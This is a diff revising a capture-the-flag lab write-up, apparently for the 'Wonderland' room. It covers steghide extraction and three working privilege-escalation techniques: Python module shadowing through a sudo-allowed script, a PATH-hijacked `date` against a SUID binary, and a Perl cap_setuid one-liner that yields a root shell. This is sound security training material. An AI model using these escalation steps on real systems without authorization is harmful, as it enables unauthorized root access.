@@ -76,11 +76,15 @@ wget http://10.10.28.31/img/white_rabbit_1.jpg
 
 and run steghide...
 
-Unfortunately `alice_door.jpg` and `alice_door.png` don't show any result (at least not without a passphrase...) but `white_rabbit_1.jpg` seems promissing:
+`alice_door.jpg` did not yield an extraction with the attempted passphrase. `alice_door.png` is not a supported Steghide cover format: [the manual](https://manpages.debian.org/bookworm/steghide/steghide.1.en.html) lists JPEG, BMP, WAV and AU. A format error does not indicate a missing passphrase. `white_rabbit_1.jpg` does yield a hint:
 
 ``` sh
 steghide extract -sf white_rabbit_1.jpg -p ''
+```
 
+Recorded extraction and hint:
+
+``` txt
 the file "hint.txt" does already exist. overwrite ? (y/n) y
 wrote extracted data to "hint.txt".
 cat hint.txt
@@ -125,14 +129,14 @@ It is strange to see root.txt in the folder of alice.```find ./ -type f -iname "
 
 ## Escalate privileges to rabbit
 
-We see `walrus_and_the_carpenter.py` imports and calls `random` to get 10 random lines from the alice in wonderland lyrics stored in the file:
+`walrus_and_the_carpenter.py` imports `random` and selects ten lines from its poem. This is an excerpt; the room script also defines `poem`:
 
 ``` py
 import random
-[...]
+# The room script defines poem here; its text is omitted from this excerpt.
 for i in range(10):
     line = random.choice(poem.split("\n"))
-    print("The line was:\t", line)a
+    print("The line was:\t", line)
 ```
 
 Running `sudo -l` shows we can run `walrus_and_the_carpenter.py` as rabbit:
@@ -148,16 +152,16 @@ User alice may run the following commands on wonderland:
     (rabbit) /usr/bin/python3.6 /home/alice/walrus_and_the_carpenter.py
 ```
 
-To escalate privileges we can misuse the fact that we can run `walrus_and_the_carpenter.py` by creating our own `random.py` with the following content to overwrite the random function imported and called in `walrus_and_the_carpenter.py`
+This is Python **module shadowing**. Save the following as `/home/alice/random.py`, beside `/home/alice/walrus_and_the_carpenter.py`. Python searches the script directory before the standard library in this invocation; merely changing the working directory or `PATH` is not the mechanism. Replacing the process avoids spawning another shell on every `choice()` call after a shell exits:
 
 ``` py
 import os
 
 def choice(argument):
-    os.system("/bin/bash")
+    os.execl("/bin/bash", "bash")
 ```
 
-Running `walrus_and_the_carpenter.py` with our `random.py` will now give us prompt as rabbit:
+Use the exact interpreter and script allowed by the sudo rule; substituting another Python version does not satisfy it:
 
 ``` sh
 sudo -u rabbit /usr/bin/python3.6 /home/alice/walrus_and_the_carpenter.py
@@ -300,16 +304,17 @@ __cxa_finalize@@GLIBC_2.2.5
 .comment
 ```
 
-We see the program calls `date` in this line: ```/bin/echo -n 'Probably by ' && date --date='next hour' -R```. Just like with "random" from above, let's create our own `date` file e.g.:
+The program invokes unqualified `date` in `/bin/echo -n 'Probably by ' && date --date='next hour' -R`. Unlike Python module shadowing, this is command lookup through `PATH`. In rabbit's shell, create `/home/rabbit/date`:
 
 ``` sh
-#!/bin/sh
-bash
+printf '%s\n' '#!/bin/sh' 'exec /bin/bash' > /home/rabbit/date
+chmod 755 /home/rabbit/date
+export PATH="/home/rabbit:$PATH"
 ```
 
-Now, let's change the file to be executable by everyone: ```chmod +x date``` and add it to the path variables: ```PATH=/home/rabbit:$PATH```
+The helper must be executable, and the modified PATH must be exported so the child process receives it.
 
-If we now execute `./teaParty` we get a shell as hatter:
+Executing `./teaParty` produced a shell as hatter in this room. Its root-owned SUID bit alone does not establish the final shell identity: the program also calls `setuid` and `setgid`. Confirm with `id`.
 
 ``` txt
 Welcome to the tea party!
@@ -333,10 +338,10 @@ There is another thing we can check: With `getcap -r / 2>/dev/null` we can check
 /usr/bin/perl = cap_setuid+ep
 ```
 
-Let's run a perl script misusing the capabilities from [GTOBins](https://gtfobins.github.io/gtfobins/perl/#capabilities): "If the binary has the Linux CAP_SETUID capability set or it is executed by another binary with the capability set, it can be used as a backdoor to maintain privileged access by manipulating its own process UID."
+Group ownership is not what grants root access here. The `cap_setuid+ep` file capability lets this Perl process change its UID. Use the room's capable binary as described by [GTFOBins](https://gtfobins.github.io/gtfobins/perl/#capabilities), checking that the UID change succeeds:
 
-```perl
-/usr/bin/perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/sh";'
+``` sh
+/usr/bin/perl -e 'use POSIX qw(setuid); setuid(0); die "setuid failed: $!\n" unless $< == 0 && $> == 0; exec "/bin/sh"; die "exec failed: $!\n";'
 ```
 
 We are now root and can read the root.txt in the home folder of alice:
